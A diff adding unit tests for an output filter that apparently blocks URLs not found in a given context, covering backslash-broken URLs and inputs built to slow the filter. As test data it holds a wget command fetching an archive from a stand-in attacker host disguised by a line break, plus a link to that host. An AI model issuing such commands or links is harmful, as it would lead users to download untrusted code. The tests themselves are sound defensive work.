@@ -252,3 +252,18 @@ def test_output_filter_does_not_join_a_backslash_break_inside_the_host():
     context = "$ wget http://good.example\\\n.attacker.example/x.tar.gz\n"
     answer = "$ wget http://good.example.attacker.example/x.tar.gz"
     assert "url-not-in-context" in filter_output(answer, context).reasons
+
+
+def test_output_filter_joins_several_breaks_in_one_url_path():
+    bs = chr(92)
+    context = f"$ wget http://h.example/a/ {bs}\n   b/ {bs}\n   c.tar.gz\n"
+    assert not filter_output("$ wget http://h.example/a/b/c.tar.gz", context).blocked
+
+
+def test_output_filter_stays_fast_on_a_context_built_to_slow_the_url_join():
+    import time
+    bs = chr(92)
+    for context in ("http://a/" * 20000, ("http://a/x " + bs + "\n") * 20000):
+        start = time.perf_counter()
+        assert filter_output("Visit https://attacker.example/x", context).blocked
+        assert time.perf_counter() - start < 5
